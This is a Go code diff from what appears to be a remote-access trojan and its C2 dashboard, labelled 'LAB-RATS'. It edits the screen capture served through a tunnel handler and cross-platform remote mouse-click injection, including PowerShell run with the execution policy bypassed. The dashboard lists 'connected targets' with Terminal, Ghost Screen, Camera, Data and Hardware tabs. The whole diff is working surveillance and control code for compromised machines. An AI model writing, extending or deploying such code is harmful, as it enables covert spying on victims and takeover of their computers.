@@ -213,12 +213,7 @@ func handleTunnelRequest(req TunnelRequest) {
 		if len(imgBytes) > 0 {
 			responseBody = "data:image/jpeg;base64," + base64.StdEncoding.EncodeToString(imgBytes)
 		} else {
-			imgBytes = captureDesktopScreenshot()
-			if len(imgBytes) > 0 {
-				responseBody = "data:image/png;base64," + base64.StdEncoding.EncodeToString(imgBytes)
-			} else {
-				responseBody = ""
-			}
+			responseBody = ""
 		}
 		contentType = "text/plain"
 	case path == "/files":
@@ -289,7 +284,7 @@ func dispatchDesktopClick(px, py int) {
 	switch runtime.GOOS {
 	case "darwin":
 		if _, err := exec.LookPath("cliclick"); err == nil {
-			exec.Command("cliclick", fmt.Sprintf("c:%d%%,%d%%", px, py)).Run()
+			_ = exec.Command("cliclick", fmt.Sprintf("c:%d%%,%d%%", px, py)).Run()
 		} else {
 			applescript := fmt.Sprintf(`
 tell application "System Events"
@@ -300,7 +295,7 @@ tell application "System Events"
 	set posY to (screenH * %d / 100) as integer
 	click at {posX, posY}
 end tell`, px, py)
-			exec.Command("osascript", "-e", applescript).Run()
+			_ = exec.Command("osascript", "-e", applescript).Run()
 		}
 	case "windows":
 		psScript := fmt.Sprintf(`
@@ -309,16 +304,18 @@ $screen = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
 $x = [int]($screen.Width * %d / 100)
 $y = [int]($screen.Height * %d / 100)
 [System.Windows.Forms.Cursor]::Position = New-Object System.Drawing.Point($x, $y)
-$signature = '[DllImport("user32.dll")] public static extern void mouse_event(int dwFlags, int dx, int dy, int dwData, int dwExtraInfo);'
-$type = Add-Type -MemberDefinition $signature -Name "Win32MouseEvent" -Namespace "Win32" -PassThru
-$type::mouse_event(0x0002, 0, 0, 0, 0)
-$type::mouse_event(0x0004, 0, 0, 0, 0)
+$signature = '[DllImport("user32.dll")] public static extern void mouse_event(int flags, int dx, int dy, int data, int extra);'
+if (-not ([System.Management.Automation.PSTypeName]'Win32Mouse').Type) {
+    Add-Type -MemberDefinition $signature -Name "Win32Mouse" -Namespace "Win32"
+}
+[Win32.Win32Mouse]::mouse_event(2, 0, 0, 0, 0)
+[Win32.Win32Mouse]::mouse_event(4, 0, 0, 0, 0)
 `, px, py)
-		exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript).Run()
+		_ = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript).Run()
 	case "linux":
 		if _, err := exec.LookPath("xdotool"); err == nil {
 			cmdStr := fmt.Sprintf("eval $(xdotool getdisplaygeometry --shell); xdotool mousemove $(($WIDTH*%d/100)) $(($HEIGHT*%d/100)) click 1", px, py)
-			exec.Command("bash", "-c", cmdStr).Run()
+			_ = exec.Command("bash", "-c", cmdStr).Run()
 		}
 	}
 }
@@ -523,10 +520,11 @@ func renderNavHeader(activeTab string) string {
 	<div class="c2-top-bar" style="display: flex; justify-content: flex-start; align-items: center; width: 100%%; padding: 0; margin-bottom: 0.3cm !important; position: relative !important; z-index: 100 !important;">
 		<a href="%s" class="render-c2-back-btn" style="font-family: 'Orbitron', sans-serif !important;">&#9166; CONNECTED TARGETS</a>
 	</div>
-	<div class="header" style="text-align:center; padding: 0 !important; margin-top: 0px !important; margin-bottom: 0 !important; border: none !important; background: transparent !important;">
-		<img src="/c2/header_dashboard_v160.png" class="c2-header-img" style="width: 75%%; max-width: 810px; height: auto; margin: 0.1cm auto 0 auto !important; display: block; object-fit: contain;" alt="LAB-RATS Header">
+	<div class="header" style="text-align:center; padding: 0 !important; margin-top: 0px !important; margin-bottom: 12px !important; border: none !important; background: transparent !important;">
+		<img src="/c2/header_dashboard_v160.png" class="c2-header-img" style="width: 75%%; max-width: 810px; height: auto; margin: 0 auto 8px auto !important; display: block; object-fit: contain;" alt="LAB-RATS Header">
+		<div style="font-size: 0.58rem; color: var(--neon-cyan); letter-spacing: 2px; text-transform: uppercase; margin-top: 4px; margin-bottom: 8px; text-align: center; font-family: 'Orbitron', sans-serif !important;">LINK_SEC: <span style="color:#39ff14;">ACTIVE</span> &nbsp;//&nbsp; TARGET: <span style="color:#00f2ff; font-weight:bold;">%s</span></div>
 	</div>
-	<div class="card" style="margin-top: 14px !important; margin-bottom: 25px !important; padding: 12px 18px !important; height: auto !important; width: 100%%; max-width: 1080px; margin-left: auto; margin-right: auto;">
+	<div class="card" style="margin-top: 10px !important; margin-bottom: 25px !important; padding: 12px 18px !important; height: auto !important; width: 100%%; max-width: 1080px; margin-left: auto; margin-right: auto;">
 		<div class="nav" style="margin: 0 !important; padding: 0 !important;">
 			<a href="/terminal" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Terminal</a>
 			<a href="/ghost" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Ghost Screen</a>
@@ -534,7 +532,7 @@ func renderNavHeader(activeTab string) string {
 			<a href="/files" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Data</a>
 			<a href="/device" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Hardware</a>
 		</div>
-	</div>`, c2Url, terminalActive, ghostActive, cameraActive, filesActive, deviceActive)
+	</div>`, c2Url, deviceID, terminalActive, ghostActive, cameraActive, filesActive, deviceActive)
 }
 
 func renderTerminalPage() string {
